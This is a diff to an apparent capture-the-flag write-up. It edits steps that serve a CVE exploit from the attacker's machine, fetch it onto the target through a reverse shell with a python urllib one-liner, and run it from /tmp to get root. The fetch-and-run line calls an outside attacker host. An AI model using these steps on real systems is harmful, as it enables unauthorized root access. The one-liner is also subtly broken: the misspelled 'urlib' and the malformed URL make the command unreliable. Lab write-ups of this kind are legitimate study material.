@@ -42,7 +42,7 @@ python3 -m http.server 9000
 ```
 then we used the reverse shell to download it and compile it on the target machine using:
 ```
-python3 -c "import urllib.request;urlib.request.urlretrieve('http://<your-ip>:/9000/cve','cve')"
+python3 -c "import urllib.request;urlib.request.urlretrieve('http://<your-ip>:/9000/cve','/tmp/cve')"
 ```
 #### REMARK: YOU GET UR IP USING THIS COMMAND:
 ```
@@ -50,6 +50,7 @@ ip a | grep inet
 ```
 then we make it executable and run it to get root access and the flag:
 ```
+cd /tmp
 chmod  +x cve
 ./cve
 ```
